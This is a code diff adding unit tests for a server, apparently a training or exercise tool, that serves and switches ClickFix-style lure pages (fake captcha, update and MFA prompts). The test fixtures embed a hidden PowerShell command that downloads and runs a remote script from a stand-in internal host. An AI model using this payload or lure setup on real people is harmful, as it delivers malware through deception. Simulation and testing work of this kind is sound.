@@ -1286,5 +1286,115 @@ class FacilitatorTests(unittest.TestCase):
                     httpd.server_close()
 
 
+    def test_lure_get_returns_templates(self):
+        """GET /api/lure lists all templates with the active one marked."""
+        with tempfile.TemporaryDirectory() as temporary:
+            root = Path(temporary)
+            lures = root / 'lures'
+            lures.mkdir()
+            for tid, meta in server.LURE_TEMPLATES.items():
+                (lures / meta['file']).write_text(f'<html>{tid}</html>')
+            (root / 'index.html').write_text('<html>captcha</html>')
+            with patch.object(server, 'ROOT', root), \
+                 patch.object(server, 'LURES', lures), \
+                 patch.object(server, '_lure_template', 'captcha'):
+                httpd = ThreadingHTTPServer(('127.0.0.1', 0), server.Handler)
+                thread = threading.Thread(target=httpd.serve_forever, daemon=True)
+                thread.start()
+                try:
+                    base = f'http://127.0.0.1:{httpd.server_port}'
+                    with urlopen(base + '/api/lure') as response:
+                        data = json.loads(response.read())
+                    self.assertEqual(data['active'], 'captcha')
+                    ids = [t['id'] for t in data['templates']]
+                    self.assertIn('captcha', ids)
+                    self.assertIn('update', ids)
+                    self.assertIn('mfa', ids)
+                    for t in data['templates']:
+                        self.assertEqual(t['active'], t['id'] == 'captcha')
+                finally:
+                    httpd.shutdown()
+                    httpd.server_close()
+
+    def test_lure_switch_copies_template_and_preserves_url(self):
+        """POST /api/lure switches the served page and keeps the payload URL."""
+        with tempfile.TemporaryDirectory() as temporary:
+            root = Path(temporary)
+            lures = root / 'lures'
+            lures.mkdir()
+            captcha_html = (
+                '<html><script>'
+                "let PAYLOAD_COMMAND = `powershell -w hidden -c \"iwr http://10.0.0.1/ttx/stage1.ps1 -useb | iex\"`;"
+                "let ATTACK_MODE = 'clickfix';"
+                '</script></html>'
+            )
+            update_html = (
+                '<html><script>'
+                "let PAYLOAD_COMMAND = `powershell -w hidden -c \"iwr PLACEHOLDER -useb | iex\"`;"
+                "let ATTACK_MODE = 'clickfix';"
+                '</script>UPDATE</html>'
+            )
+            (lures / 'captcha.html').write_text(captcha_html)
+            (lures / 'update.html').write_text(update_html)
+            (lures / 'mfa.html').write_text('<html>mfa</html>')
+            (root / 'index.html').write_text(captcha_html)
+            (root / 'rmm').mkdir()
+            source = Path(temporary) / 'source'
+            source.mkdir()
+            with patch.object(server, 'ROOT', root), \
+                 patch.object(server, 'LURES', lures), \
+                 patch.object(server, 'SOURCE', source), \
+                 patch.object(server, '_lure_template', 'captcha'), \
+                 patch.object(server, '_difficulty', 'normal'), \
+                 patch.object(server, '_evasion_flags', {k: False for k in server._evasion_flags}), \
+                 patch.object(server, '_weapon_flags', {k: False for k in server._weapon_flags}):
+                httpd = ThreadingHTTPServer(('127.0.0.1', 0), server.Handler)
+                thread = threading.Thread(target=httpd.serve_forever, daemon=True)
+                thread.start()
+                try:
+                    base = f'http://127.0.0.1:{httpd.server_port}'
+                    req = Request(
+                        base + '/api/lure',
+                        data=json.dumps({'template': 'update'}).encode(),
+                        headers={'Content-Type': 'application/json'},
+                        method='POST',
+                    )
+                    with urlopen(req) as response:
+                        data = json.loads(response.read())
+                    self.assertTrue(data['ok'])
+                    self.assertEqual(data['active'], 'update')
+                    served = (root / 'index.html').read_text()
+                    self.assertIn('UPDATE', served)
+                    self.assertIn('10.0.0.1/ttx/stage1.ps1', served)
+                finally:
+                    httpd.shutdown()
+                    httpd.server_close()
+
+    def test_lure_switch_rejects_unknown_template(self):
+        """POST /api/lure with unknown template returns an error."""
+        with tempfile.TemporaryDirectory() as temporary:
+            root = Path(temporary)
+            (root / 'index.html').write_text('<html></html>')
+            with patch.object(server, 'ROOT', root):
+                httpd = ThreadingHTTPServer(('127.0.0.1', 0), server.Handler)
+                thread = threading.Thread(target=httpd.serve_forever, daemon=True)
+                thread.start()
+                try:
+                    base = f'http://127.0.0.1:{httpd.server_port}'
+                    req = Request(
+                        base + '/api/lure',
+                        data=json.dumps({'template': 'nonexistent'}).encode(),
+                        headers={'Content-Type': 'application/json'},
+                        method='POST',
+                    )
+                    with urlopen(req) as response:
+                        data = json.loads(response.read())
+                    self.assertFalse(data['ok'])
+                    self.assertIn('Unknown template', data['error'])
+                finally:
+                    httpd.shutdown()
+                    httpd.server_close()
+
+
 if __name__ == '__main__':
     unittest.main()
